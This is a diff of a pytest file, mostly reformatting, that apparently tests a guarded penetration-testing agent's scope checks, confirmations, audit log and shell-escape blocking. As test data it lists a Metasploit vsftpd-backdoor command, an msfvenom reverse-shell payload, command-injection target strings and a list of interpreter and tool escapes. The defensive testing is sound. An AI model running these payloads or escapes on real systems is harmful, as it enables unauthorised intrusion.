@@ -29,10 +29,10 @@ from core.config import ROOT, load_config
 from tools import base
 from tools.audit import AuditLog
 from tools.base import ToolError, extract_targets, is_destructive
+from tools.exploitdb import SearchExploit
 from tools.files import WriteFile, check_path, write_denied
 from tools.nmap import NmapScan
 from tools.plugins import CommandPlugin, validate_spec
-from tools.exploitdb import SearchExploit
 from tools.scope import Scope, extract_host
 from tools.shell import HostShell, KaliShell
 from tools.web import Ffuf, Nikto, Whatweb
@@ -93,7 +93,7 @@ def lab(tmp_path, monkeypatch):
         L.calls.clear()
         L.confirmer.prompts.clear()
         tool = mk(tool_cls)
-        res = tool.run(command=cmd)
+        tool.run(command=cmd)
         plan = tool.plan({"command": cmd})
         if L.calls:
             return "RAN", plan
@@ -337,7 +337,7 @@ searchsploit -x 12345
 searchsploit -p 12345
 searchsploit -t vsftpd
 searchsploit --exclude="dos" apache
-""")
+""")  # noqa: E501
 
 
 @pytest.mark.parametrize("cmd", COMMON_OK)
@@ -360,7 +360,7 @@ msfconsole -q -x 'use exploit/unix/ftp/vsftpd_234_backdoor; set RHOSTS 172.30.0.
 msfvenom -p linux/x64/shell_reverse_tcp LHOST=172.30.0.6 LPORT=4444 -f elf -o shell.elf
 searchsploit -m 12345
 python3 exploit.py 172.30.0.13
-""")
+""")  # noqa: E501
 
 
 @pytest.mark.parametrize("cmd", EXPECTED_EXPLOIT_CONFIRM)
@@ -1098,9 +1098,20 @@ def test_web_tools_out_of_scope_not_authorised(lab, cls, target):
 
 
 @pytest.mark.parametrize("cls", [Whatweb, Ffuf, Nikto])
-@pytest.mark.parametrize("target", ["-oN x", "http://172.30.0.5 http://8.8.8.8", "http://172.30.0.5;id", "$(id)",
-                                    "http://172.30.0.5/`id`", "http://１７２.３０.０.５/", "172.30.0.5\x00", "0xac1e0005",
-                                    "http://172.036.0.5/"])
+@pytest.mark.parametrize(
+    "target",
+    [
+        "-oN x",
+        "http://172.30.0.5 http://8.8.8.8",
+        "http://172.30.0.5;id",
+        "$(id)",
+        "http://172.30.0.5/`id`",
+        "http://１７２.３０.０.５/",
+        "172.30.0.5\x00",
+        "0xac1e0005",
+        "http://172.036.0.5/",
+    ],
+)
 def test_web_tools_reject_bad_targets(lab, cls, target):
     with pytest.raises(ToolError):
         lab.mk(cls).plan({"target": target})
@@ -1391,7 +1402,9 @@ def test_write_deny_allows_intended_files(raw):
 def test_write_deny_symlink_inside_write_dir_to_config_is_blocked(jail):
     from tools.base import BlockedError
     jail.cfg["tools"]["files"]["confirm_write_dirs"] = [str(jail.proj), str(ROOT)]
-    tool = WriteFile(jail.cfg, Confirmer(True), Scope(SCOPE_DATA, make_resolver()), AuditLog(str(jail.proj / "a.jsonl")))
+    tool = WriteFile(
+        jail.cfg, Confirmer(True), Scope(SCOPE_DATA, make_resolver()), AuditLog(str(jail.proj / "a.jsonl"))
+    )
     with pytest.raises(BlockedError):
         tool.plan({"path": str(jail.proj / "data" / "notes" / "cfg_link"), "content": "x"})
 
@@ -1475,8 +1488,12 @@ def test_host_shell_symlink_escape_blocked(jail, lab):
 
 def test_host_shell_read_style_args_cannot_smuggle_paths(jail, lab):
     t = HostShell(jail.cfg, lab.confirmer, lab.scope, lab.audit)
-    for cmd in (f"grep -f {jail.proj / 'link_file'} x", f"file -f {jail.proj / 'link_file'}",
-                f"wc --files0-from={jail.proj / 'link_file'}", f"head {jail.proj / 'ok.txt'} {jail.proj / 'link_file'}"):
+    for cmd in (
+        f"grep -f {jail.proj / 'link_file'} x",
+        f"file -f {jail.proj / 'link_file'}",
+        f"wc --files0-from={jail.proj / 'link_file'}",
+        f"head {jail.proj / 'ok.txt'} {jail.proj / 'link_file'}",
+    ):
         with pytest.raises(ToolError):
             t.plan({"command": cmd})
 
@@ -1525,16 +1542,30 @@ PLUGIN_ESCAPES = [
     (["runuser", "-u", "root", "--", "bash", "-c", "{x}"], "runuser"),
     (["watch", "{x}"], "watch runs its argument through sh -c"),
     (["script", "-qc", "{x}", "/dev/null"], "script -c"),
-    (["csh", "-c", "{x}"], "csh not in SHELLS"), (["tcsh", "-c", "{x}"], "tcsh"), (["mksh", "-c", "{x}"], "mksh"),
-    (["rbash", "-c", "{x}"], "rbash"), (["ksh93", "-c", "{x}"], "ksh93"), (["bash5", "-c", "{x}"], "bash5"),
-    (["php8.2", "-r", "{x}"], "versioned php"), (["lua5.4", "-e", "{x}"], "versioned lua"),
-    (["perl5.36", "-e", "{x}"], "versioned perl"), (["ruby3.1", "-e", "{x}"], "versioned ruby"),
-    (["mawk", "{x}"], "mawk/nawk not in INTERPRETERS (awk system())"), (["nawk", "{x}"], "nawk"),
-    (["sed", "-e", "{x}", "f"], "sed 'e' command"), (["expect", "-c", "{x}"], "expect"), (["tclsh", "{x}"], "tclsh"),
-    (["pwsh", "-c", "{x}"], "powershell"), (["deno", "eval", "{x}"], "deno"), (["bun", "-e", "{x}"], "bun"),
+    (["csh", "-c", "{x}"], "csh not in SHELLS"),
+    (["tcsh", "-c", "{x}"], "tcsh"),
+    (["mksh", "-c", "{x}"], "mksh"),
+    (["rbash", "-c", "{x}"], "rbash"),
+    (["ksh93", "-c", "{x}"], "ksh93"),
+    (["bash5", "-c", "{x}"], "bash5"),
+    (["php8.2", "-r", "{x}"], "versioned php"),
+    (["lua5.4", "-e", "{x}"], "versioned lua"),
+    (["perl5.36", "-e", "{x}"], "versioned perl"),
+    (["ruby3.1", "-e", "{x}"], "versioned ruby"),
+    (["mawk", "{x}"], "mawk/nawk not in INTERPRETERS (awk system())"),
+    (["nawk", "{x}"], "nawk"),
+    (["sed", "-e", "{x}", "f"], "sed 'e' command"),
+    (["expect", "-c", "{x}"], "expect"),
+    (["tclsh", "{x}"], "tclsh"),
+    (["pwsh", "-c", "{x}"], "powershell"),
+    (["deno", "eval", "{x}"], "deno"),
+    (["bun", "-e", "{x}"], "bun"),
     (["tar", "cf", "x", "--checkpoint=1", "--checkpoint-action=exec={x}", "f"], "tar checkpoint-action exec"),
-    (["git", "-c", "core.pager={x}", "log"], "git core.pager"), (["vim", "-c", "{x}"], "vim"),
-    (["gdb", "-batch", "-ex", "{x}"], "gdb"), (["make", "-f", "{x}"], "make"), (["ssh", "host", "{x}"], "ssh remote cmd"),
+    (["git", "-c", "core.pager={x}", "log"], "git core.pager"),
+    (["vim", "-c", "{x}"], "vim"),
+    (["gdb", "-batch", "-ex", "{x}"], "gdb"),
+    (["make", "-f", "{x}"], "make"),
+    (["ssh", "host", "{x}"], "ssh remote cmd"),
     (["docker", "exec", "c", "{x}"], "docker exec"),
 ]
 
@@ -1675,8 +1706,10 @@ def test_no_confirmer_counts_as_no(lab):
 def test_audit_log_written_for_blocked_and_allowed(lab):
     lab.mk(KaliShell).run(command="nmap 8.8.8.8")
     lab.mk(KaliShell).run(command="nmap 172.30.0.5")
-    rows = [__import__("json").loads(l) for l in Path(lab.cfg["tools"]["audit_log"]).read_text().splitlines()]
-    assert len(rows) == 2 and rows[0]["scope_decision"].startswith("blocked") and rows[1]["scope_decision"] == "in_scope"
+    rows = [__import__("json").loads(ln) for ln in Path(lab.cfg["tools"]["audit_log"]).read_text().splitlines()]
+    assert (
+        len(rows) == 2 and rows[0]["scope_decision"].startswith("blocked") and rows[1]["scope_decision"] == "in_scope"
+    )
 
 
 def test_config_tools_section_sane():
